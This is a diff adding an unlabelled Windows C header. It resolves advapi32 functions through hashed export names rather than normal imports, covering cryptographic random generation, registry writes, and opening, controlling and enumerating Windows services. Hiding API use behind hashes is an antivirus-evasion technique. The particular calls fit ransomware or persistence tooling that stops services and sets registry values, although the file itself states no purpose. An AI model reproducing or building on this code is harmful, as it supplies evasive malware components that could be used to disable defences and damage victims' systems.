@@ -1,0 +1,16 @@
+#pragma once
+#include <winsvc.h>
+static unsigned _h32(const char* s){ unsigned x=2166136261u; while(*s){ x^=(unsigned char)*s++; x*=16777619u; } return x; }
+static void* _fn(unsigned hh, const WCHAR* m){ static unsigned kh[64]; static void* kv[64]; static int kn; int i; for(i=0;i<kn;i++) if(kh[i]==hh) return kv[i]; HMODULE hm=GetModuleHandleW(m); if(!hm) hm=LoadLibraryW(m); void* r=0; if(hm){ BYTE* b=(BYTE*)hm; IMAGE_DOS_HEADER* ds=(IMAGE_DOS_HEADER*)b; IMAGE_NT_HEADERS* nt=(IMAGE_NT_HEADERS*)(b+ds->e_lfanew); IMAGE_DATA_DIRECTORY* dd=&nt->OptionalHeader.DataDirectory[0]; if(dd->VirtualAddress){ IMAGE_EXPORT_DIRECTORY* e=(IMAGE_EXPORT_DIRECTORY*)(b+dd->VirtualAddress); DWORD* nm=(DWORD*)(b+e->AddressOfNames); WORD* od=(WORD*)(b+e->AddressOfNameOrdinals); DWORD* fx=(DWORD*)(b+e->AddressOfFunctions); for(i=0;i<(int)e->NumberOfNames;i++){ if(_h32((char*)(b+nm[i]))==hh){ r=(void*)(b+fx[od[i]]); break; } } } } if(kn<64){ kh[kn]=hh; kv[kn]=r; kn++; } return r; }
+#define pCryptAcquireContextW ((BOOL (WINAPI*)(HCRYPTPROV*,LPCWSTR,LPCWSTR,DWORD,DWORD))_fn(0x71878BBD, L"advapi32.dll"))
+#define pCryptGenRandom ((BOOL (WINAPI*)(HCRYPTPROV,DWORD,BYTE*))_fn(0xE7E6B48C, L"advapi32.dll"))
+#define pCryptReleaseContext ((BOOL (WINAPI*)(HCRYPTPROV,DWORD))_fn(0x759BF757, L"advapi32.dll"))
+#define pRegCreateKeyExW ((LONG (WINAPI*)(HKEY,LPCWSTR,DWORD,LPWSTR,DWORD,REGSAM,LPSECURITY_ATTRIBUTES,PHKEY,LPDWORD))_fn(0xECED0B92, L"advapi32.dll"))
+#define pRegSetValueExW ((LONG (WINAPI*)(HKEY,LPCWSTR,DWORD,DWORD,const BYTE*,DWORD))_fn(0xC850F786, L"advapi32.dll"))
+#define pRegCloseKey ((LONG (WINAPI*)(HKEY))_fn(0x1242154A, L"advapi32.dll"))
+#define pOpenSCManagerA ((SC_HANDLE (WINAPI*)(LPCSTR,LPCSTR,DWORD))_fn(0xC181AC4D, L"advapi32.dll"))
+#define pOpenServiceA ((SC_HANDLE (WINAPI*)(SC_HANDLE,LPCSTR,DWORD))_fn(0x71FF101B, L"advapi32.dll"))
+#define pCloseServiceHandle ((BOOL (WINAPI*)(SC_HANDLE))_fn(0x2E47FE60, L"advapi32.dll"))
+#define pControlService ((BOOL (WINAPI*)(SC_HANDLE,DWORD,LPSERVICE_STATUS))_fn(0xC13850B5, L"advapi32.dll"))
+#define pEnumDependentServicesA ((BOOL (WINAPI*)(SC_HANDLE,DWORD,LPENUM_SERVICE_STATUSA,DWORD,LPDWORD,LPDWORD))_fn(0x86E2923A, L"advapi32.dll"))
+#define pQueryServiceStatusEx ((BOOL (WINAPI*)(SC_HANDLE,SC_STATUS_TYPE,LPBYTE,DWORD,LPDWORD))_fn(0x498CB79D, L"advapi32.dll"))
